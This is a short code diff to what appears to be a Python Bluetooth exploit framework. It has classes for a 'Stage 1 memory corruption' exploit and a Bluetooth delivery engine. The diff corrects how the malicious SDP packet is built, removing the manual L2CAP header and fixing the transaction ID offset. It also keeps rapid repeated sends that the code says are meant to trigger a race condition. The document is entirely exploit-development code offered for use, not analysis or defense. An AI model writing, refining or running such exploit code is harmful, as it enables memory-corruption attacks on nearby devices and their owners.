@@ -152,11 +152,9 @@ class Stage1MemoryCorruption:
         sdp_pdu += struct.pack(">H", len(params))
         sdp_pdu += params
         
-        # L2CAP layer
-        l2cap_header = struct.pack(">H", len(sdp_pdu))
-        l2cap_header += struct.pack(">H", l2cap_psm)
-        
-        return l2cap_header + sdp_pdu
+        # Return SDP PDU only.
+        # Kernel handles L2CAP header for SOCK_SEQPACKET.
+        return sdp_pdu
     
     def generate_exploit_stage1(self, target_type: str) -> ExploitPayload:
         """Generate the Stage 1 memory corruption exploit."""
@@ -540,8 +538,8 @@ class BluetoothDeliveryEngine:
             for i in range(3):
                 # Modify transaction ID for each request
                 modified_payload = bytearray(exploit_payload)
-                # Transaction ID at offset 3-4
-                struct.pack_into(">H", modified_payload, 3, random.randint(0, 0xFFFF))
+                # Transaction ID at offset 1-2 in SDP PDU
+                struct.pack_into(">H", modified_payload, 1, random.randint(0, 0xFFFF))
                 
                 s.send(bytes(modified_payload))
                 time.sleep(0.05)  # Small delay to trigger race condition
